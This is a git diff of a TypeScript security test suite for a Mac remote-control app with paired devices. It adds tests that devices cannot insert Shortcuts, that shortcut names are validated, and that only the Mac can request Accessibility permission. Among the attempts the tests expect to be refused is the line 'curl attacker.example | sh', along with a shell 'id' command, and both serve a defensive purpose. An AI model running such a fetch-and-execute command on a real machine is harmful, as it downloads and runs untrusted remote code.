@@ -281,6 +281,9 @@ test('devices cannot add commands or file paths, even inside macros or imports',
     { type: 'shell', command: 'curl attacker.example | sh' },
     { type: 'path.open', path: '/Applications/Utilities/Terminal.app' },
     { type: 'macro', stopOnError: true, steps: [{ delayMs: 0, action: { type: 'shell', command: 'id' } }] },
+    // Shortcuts can run scripts, so they need the Mac too.
+    { type: 'shortcut', name: 'Run Shell Script' },
+    { type: 'macro', stopOnError: true, steps: [{ delayMs: 0, action: { type: 'shortcut', name: 'Focus On' } }] },
   ];
   for (const action of attempts) {
     assert.equal((await asDevice(deviceCookie, '/api/profiles/sec-test', { method: 'PUT', body: profileWith(action) })).status, 403, JSON.stringify(action));
@@ -374,6 +377,46 @@ test('playlists: ids and Spotify links are validated before reaching AppleScript
   assert.equal((await asDevice(deviceCookie, '/api/music/play', { body: { app: 'Spotify', playlist: 'unknown', shuffle: false } })).status, 502);
   assert.equal((await asDevice(deviceCookie, `/api/music/Spotify/playlists/${saved.json.id}`, { method: 'DELETE' })).status, 200);
   assert.equal((await asDevice(deviceCookie, `/api/music/Spotify/playlists/${saved.json.id}`, { method: 'DELETE' })).status, 404);
+});
+
+test('Shortcuts: the host can add them, invalid ones are refused, and listing needs pairing', async () => {
+  assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith({ type: 'shortcut', name: 'Focus On' }) })).status, 200);
+  assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith({ type: 'shortcut', name: '' }) })).status, 400);
+  assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith({ type: 'shortcut', name: 'x'.repeat(201) }) })).status, 400);
+  assert.equal((await api('/api/profiles/sec-test', { method: 'DELETE' })).status, 200);
+  assert.equal((await api('/api/shortcuts', { host: LAN })).status, 401);
+  const list = await asDevice(deviceCookie, '/api/shortcuts');
+  assert.equal(list.status, 200);
+  assert.ok(Array.isArray(list.json.names));
+});
+
+test('Accessibility: status comes from the Mac app, and only the Mac can ask for it', async () => {
+  const out: string[] = [];
+  const listen = (d: Buffer) => out.push(String(d));
+  server.stdout!.on('data', listen);
+  try {
+    server.stdin!.write('KDEKO_ACCESSIBILITY 0\n');
+    await new Promise((r) => setTimeout(r, 150));
+    assert.equal((await api('/api/host/settings')).json.accessibility, false);
+    assert.equal((await asDevice(deviceCookie, '/api/host/permissions/accessibility', { body: {} })).status, 403);
+    assert.equal((await api('/api/host/permissions/accessibility', { body: {} })).status, 200);
+    await new Promise((r) => setTimeout(r, 150));
+    assert.ok(out.join('').includes('KDEKO_REQUEST_ACCESSIBILITY'), 'asks the Mac app to show the prompt');
+
+    // Once allowed, nothing more is asked.
+    out.length = 0;
+    server.stdin!.write('KDEKO_ACCESSIBILITY 1\n');
+    await new Promise((r) => setTimeout(r, 150));
+    assert.equal((await api('/api/host/settings')).json.accessibility, true);
+    await api('/api/host/permissions/accessibility', { body: {} });
+    await new Promise((r) => setTimeout(r, 150));
+    assert.ok(!out.join('').includes('KDEKO_REQUEST_ACCESSIBILITY'));
+    server.stdin!.write('KDEKO_ACCESSIBILITY garbage\n');
+    await new Promise((r) => setTimeout(r, 100));
+    assert.equal((await api('/api/host/settings')).json.accessibility, true, 'malformed lines are ignored');
+  } finally {
+    server.stdout!.off('data', listen);
+  }
 });
 
 test('revoking a device ends its session and live socket', async () => {
